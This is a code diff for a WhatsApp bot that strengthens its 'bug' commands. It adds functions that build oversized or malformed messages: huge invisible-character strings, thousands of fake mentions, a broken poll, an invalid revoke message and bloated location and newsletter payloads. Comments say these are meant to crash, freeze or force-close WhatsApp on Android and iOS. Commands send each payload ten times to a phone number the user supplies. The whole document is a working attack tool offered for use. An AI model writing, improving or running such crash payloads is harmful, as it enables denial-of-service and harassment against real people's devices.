@@ -201,49 +201,232 @@ const reply = async (text) => rich.sendMessage(m.chat, {
         }, { quoted: fakeSystem });
 
 
+// =====================================================================
+// BLOC 1 : FONCTIONS ANDROID
+// =====================================================================
+
+// Correspond au case "protocolzero" et "forceclose"
 async function VsxBlankNewlaster(rich, target) {
- try {
-  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-
-    newsletterAdminInviteMessage: {
-      newsletterJid: "1234567890@newsletter",
-      newsletterName: "ꦾ" + "ꦽ".repeat(30000),
-      jpegThumbnail: Buffer.alloc(10),
-      caption:"ꦾ" + "ꦽ".repeat(30000),
-      inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
-
-      inviteMessage: "Hi bro it's me from natsu"
-    },
-
-    contextInfo: {
-      mentionedJid: [
-        "0@s.whatsapp.net"
-      ],
-      forwardingScore: 1,
-      isForwarded: true,
-      businessMessageForwardInfo: {
-        businessOwnerJid: "242068586731@s.whatsapp.net"
+  try {
+    // On garde la base de ta fonction, mais on augmente le poids de ouf.
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      newsletterAdminInviteMessage: {
+        newsletterJid: "1234567890@newsletter",
+        newsletterName: "ꦾ" + "ꦽ".repeat(90000), // 3x plus lourd
+        jpegThumbnail: Buffer.alloc(30000), // 30 Ko au lieu de 10
+        caption: "ꦾ" + "ꦽ".repeat(90000),
+        inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
+        inviteMessage: "Hi bro it's me from natsu"
       },
-      externalAdReply: {
-        title: "ꦽ".repeat(30000),
-        body: "ꦾ".repeat(30000),
-        thumbnail: Buffer.alloc(10),
-        mediaType: 1,
-        renderLargerThumbnail: false,
-        showAdAttribution: true,
+      contextInfo: {
+        mentionedJid: Array(1000).fill("0@s.whatsapp.net"), // 1000 mentions = lag
+        forwardingScore: 3,
+        isForwarded: true,
+        businessMessageForwardInfo: {
+          businessOwnerJid: "242068586731@s.whatsapp.net"
+        },
+        externalAdReply: {
+          title: "ꦽ".repeat(90000),
+          body: "ꦾ".repeat(90000),
+          thumbnail: Buffer.alloc(30000),
+          mediaType: 1,
+          renderLargerThumbnail: false,
+          showAdAttribution: true,
+        }
       }
-    }
+    }), { userJid: rich.user.id })
 
-  }), { userJid: rich.user.id })
-
-  await rich.relayMessage(target, message.message, { messageId: message.key.id })
-  return true
- } catch (e) {
-  // Sans ce bloc, l'erreur partait dans le catch global et rien ne s'affichait.
-  console.log('VsxBlankNewlaster: envoi impossible vers', target, '-', e?.message || e)
-  return { ok: false, error: String(e?.message || e) }
- }
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    console.log('VsxBlankNewlaster: envoi impossible vers', target, '-', e?.message || e)
+    return { ok: false, error: String(e?.message || e) }
+  }
 }
+
+// Correspond au case "ghost-hard" et "delayghost"
+// Force close Android via fichier de localisation lourd
+async function VsxLocationCrashAndroid(rich, target) {
+  try {
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      locationMessage: {
+        degreesLatitude: 999.999999,
+        degreesLongitude: 999.999999,
+        accuracyInMeters: 999999,
+        speedInMps: 999999,
+        degreesExpectation: 999999,
+        caption: "ꦽ".repeat(90000),
+        contextInfo: {
+          mentionedJid: Array(2000).fill("0@s.whatsapp.net"), // 2000 mentions
+          forwardingScore: 999,
+          isForwarded: true,
+          externalAdReply: {
+            title: "ꦽ".repeat(90000),
+            body: "ꦾ".repeat(90000),
+            thumbnail: Buffer.alloc(50000),
+            mediaType: 1,
+            renderLargerThumbnail: true,
+            showAdAttribution: true
+          }
+        }
+      }
+    }), { userJid: rich.user.id })
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    return { ok: false, error: String(e?.message || e) }
+  }
+  }
+
+  // Correspond au case "killandro" et "invisible"
+// Freeze massif via mentions infinies
+async function VsxFreezeUIAndroid(rich, target) {
+  try {
+    const fakeJids = [];
+    for (let i = 0; i < 5000; i++) {
+      fakeJids.push(`${Math.floor(Math.random() * 1e15)}@s.whatsapp.net`);
+    }
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      extendedTextMessage: {
+        text: "\u200B".repeat(10000),
+        contextInfo: {
+          mentionedJid: fakeJids,
+          forwardingScore: 999,
+          isForwarded: true,
+          externalAdReply: {
+            title: "ꦽ".repeat(90000),
+            body: "ꦾ".repeat(90000),
+            thumbnail: Buffer.alloc(50000),
+            mediaType: 1,
+            renderLargerThumbnail: true,
+            showAdAttribution: true
+          }
+        }
+      }
+    }), { userJid: rich.user.id })
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    return { ok: false, error: String(e?.message || e) }
+  }
+}
+// =====================================================================
+// BLOC 2 : FONCTIONS IPHONE
+// =====================================================================
+
+// Correspond au case "freezer-ui" et "ios-killer"
+// Crash UI iOS via sondage malformé (UIKit crash)
+async function VsxPollCrashiOS(rich, target) {
+  try {
+    const options = Array(2000).fill({ optionName: "\u200B".repeat(50) });
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      pollCreationMessage: {
+        name: "\u200B".repeat(10000),
+        options: options,
+        selectableOptionsCount: 99999,
+        contextInfo: {
+          mentionedJid: Array(1000).fill("0@s.whatsapp.net"),
+          forwardingScore: 99,
+          isForwarded: true
+        }
+      }
+    }), { userJid: rich.user.id })
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    return { ok: false, error: String(e?.message || e) }
+  }
+}
+
+// Correspond au case "nightmare" et "ios-crash"
+// Invisible lourd qui fait laguer iOS
+async function VsxInvisibleHeavyiOS(rich, target) {
+  try {
+    const invisible = "\u200B\u200C\u200D\uFEFF".repeat(50000); // ~200Ko
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      extendedTextMessage: {
+        text: invisible,
+        contextInfo: {
+          mentionedJid: Array(1000).fill("0@s.whatsapp.net"),
+          forwardingScore: 1,
+          isForwarded: true
+        }
+      }
+    }), { userJid: rich.user.id })
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    return { ok: false, error: String(e?.message || e) }
+  }
+}
+
+// Correspond au case "ghostuis" et "appleios"
+// Force close iOS via protocole REVOKE invalide
+async function VsxForceCloseiOS(rich, target) {
+  try {
+    const fakeKey = {
+      remoteJid: target,
+      fromMe: false,
+      id: "3EB0" + "A".repeat(32),
+      participant: "0@s.whatsapp.net"
+    };
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      protocolMessage: {
+        key: fakeKey,
+        type: 0,
+      },
+      contextInfo: {
+        mentionedJid: Array(2000).fill("0@s.whatsapp.net"),
+        forwardingScore: 999,
+        isForwarded: true
+      }
+    }), { userJid: rich.user.id })
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    return { ok: false, error: String(e?.message || e) }
+  }
+}
+
+// Correspond au case "null-uis" et "machin"
+// Combo final : newsletter + mentions + buffer
+async function VsxNuclearPayload(rich, target) {
+  try {
+    const bigString = "ꦾ" + "ꦽ".repeat(100000);
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      newsletterAdminInviteMessage: {
+        newsletterJid: "1234567890@newsletter",
+        newsletterName: bigString,
+        jpegThumbnail: Buffer.alloc(50000),
+        caption: bigString,
+        inviteExpiration: Math.floor(Date.now() / 1000) + (30 * 24 * 60 * 60),
+        inviteMessage: "Hi bro it's me from natsu"
+      },
+      contextInfo: {
+        mentionedJid: Array(2000).fill("0@s.whatsapp.net"),
+        forwardingScore: 999,
+        isForwarded: true,
+        businessMessageForwardInfo: { businessOwnerJid: "242068586731@s.whatsapp.net" },
+        externalAdReply: {
+          title: bigString,
+          body: bigString,
+          thumbnail: Buffer.alloc(50000),
+          mediaType: 1,
+          renderLargerThumbnail: true,
+          showAdAttribution: true,
+        }
+      }
+    }), { userJid: rich.user.id })
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    return { ok: false, error: String(e?.message || e) }
+  }
+}
+
+
+
+
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
     image: { url: imageUrl },
@@ -313,7 +496,7 @@ async function doneress () {
   const channel = 'https://whatsapp.com/channel/0029VbC1s7fFnSz1YhZYc01h'
   const heure = new Date().toLocaleTimeString('en-GB', { hour: '2-digit', minute: '2-digit' })
 
-  const ressdone = `
+    const ressdone = `
 ╔═━━━━━━━━━◈━━━━━━━━━═╗
 │ ─( P҇r҇o҇c҇e҇s҇s҇ A҇c҇t҇i҇v҇e҇d҇ S҇e҇n҇d ҇🦠 )─
 │
@@ -535,7 +718,7 @@ Format: .bot 242xxxxxxx`);
   const target = text.split("|")[0];
   const sjid = m.mentionedJid[0] ? m.mentionedJid[0] : m.quoted ? m.quoted.sender : target.replace(/[^0-9]/g,'') + "@s.whatsapp.net";
 
-  var contactInfo = await rich.onWhatsApp(sjid);
+    var contactInfo = await rich.onWhatsApp(sjid);
   if (contactInfo.length === 0) {
     return reply("This number is not registered on WhatsApp.");
   }
@@ -701,185 +884,21 @@ break;
 
 // 🔹 Bug — dernières commandes du fichier
 
-
 // ═══════════════════════════════════════════════════════════
-//  BUG ANDROID  —  un case par commande
+//  CASE ANDROID
 // ═══════════════════════════════════════════════════════════
-case "protocolzero": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
-case "blank-ish": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
-
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
-case "ghost-hard": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
-
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
-case "delayghost": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
-
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
-case "killandro": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
-
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
+case "protocolzero":
 case "forceclose": {
   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
   await reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
 ╰─────────────────❍
 
   ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
 
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
   let fails = 0
   for (let i = 0; i < 10; i++) {
     const envoi = await VsxBlankNewlaster(rich, target)
@@ -887,271 +906,178 @@ case "forceclose": {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
     }
+    await sleep(1500) // AJOUT DU DELAY
   }
   if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
+    await reply(`⚠️ Send to ${target} failed.\nReason : all 10 payloads were refused.`)
   }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
   await doneress()
 }
 break
 
+case "ghost-hard":
+case "delayghost": {
+  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
+
+  await reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
+╰─────────────────❍
+
+  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
+
+  let fails = 0
+  for (let i = 0; i < 10; i++) {
+    const envoi = await VsxLocationCrashAndroid(rich, target)
+    if (envoi && envoi.ok === false) {
+      fails++
+      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
+    }
+    await sleep(1500)
+  }
+  if (fails === 10) {
+    await reply(`⚠️ Send to ${target} failed.\nReason : all 10 payloads were refused.`)
+  }
+  await doneress()
+}
+break
+
+case "killandro":
 case "invisible": {
   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
   await reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
 ╰─────────────────❍
 
   ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
 
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
+    const envoi = await VsxFreezeUIAndroid(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
     }
+    await sleep(1500)
   }
   if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
+    await reply(`⚠️ Send to ${target} failed.\nReason : all 10 payloads were refused.`)
   }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
   await doneress()
 }
 break
 
 // ═══════════════════════════════════════════════════════════
-//  BUG IPHONE  —  un case par commande
+//  CASE IPHONE
 // ═══════════════════════════════════════════════════════════
-case "freezer-ui": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
+case "freezer-ui":
 case "ios-killer": {
   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
   await reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
 ╰─────────────────❍
 
   ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
 
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
+    const envoi = await VsxPollCrashiOS(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
     }
+    await sleep(1500)
   }
   if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
+    await reply(`⚠️ Send to ${target} failed.\nReason : all 10 payloads were refused.`)
   }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
   await doneress()
 }
 break
 
-case "nightmare": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
-
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
+case "nightmare":
 case "ios-crash": {
   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
   await reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
 ╰─────────────────❍
 
   ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
 
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
+    const envoi = await VsxInvisibleHeavyiOS(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
     }
+    await sleep(1500)
   }
   if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
+    await reply(`⚠️ Send to ${target} failed.\nReason : all 10 payloads were refused.`)
   }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
   await doneress()
 }
 break
 
-case "ghostuis": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
-
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
-
+case "ghostuis":
 case "appleios": {
   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
   await reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
 ╰─────────────────❍
 
   ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
 
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
+    const envoi = await VsxForceCloseiOS(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
     }
+    await sleep(1500)
   }
   if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
+    await reply(`⚠️ Send to ${target} failed.\nReason : all 10 payloads were refused.`)
   }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
   await doneress()
 }
 break
 
-case "null-uis": {
+case "null-uis":
+case "machin":
+case "blank-ish": {
   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
 
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
   await reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
 ╰─────────────────❍
 
   ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
 
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
+    const envoi = await VsxNuclearPayload(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
     }
+    await sleep(1500)
   }
   if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
+    await reply(`⚠️ Send to ${target} failed.\nReason : all 10 payloads were refused.`)
   }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
   await doneress()
 }
 break
@@ -1159,37 +1085,6 @@ break
 // ═══════════════════════════════════════════════════════════
 //  BUG GÉNÉRIQUE  —  .machin
 // ═══════════════════════════════════════════════════════════
-case "machin": {
-  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
-
-  const pepec = (args[0] || "").replace(/[^0-9]/g, "")
-  const target = pepec + '@s.whatsapp.net'
-
-  // 1) Le texte « Process Bug Activated » d'abord, attendu : il arrive avant
-  //    le payload.
-  await reply(`╭─────────────────❍
-│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
-╰─────────────────❍
-
-  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
-
-  // 2) 10 payloads, un par un. Une erreur n'arrête pas la rafale.
-  let fails = 0
-  for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
-    if (envoi && envoi.ok === false) {
-      fails++
-      console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
-    }
-  }
-  if (fails === 10) {
-    await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
-  }
-
-  // 3) La confirmation photo, en dernier, une seule fois.
-  await doneress()
-}
-break
 
 default:
 if (body.startsWith('<')) {
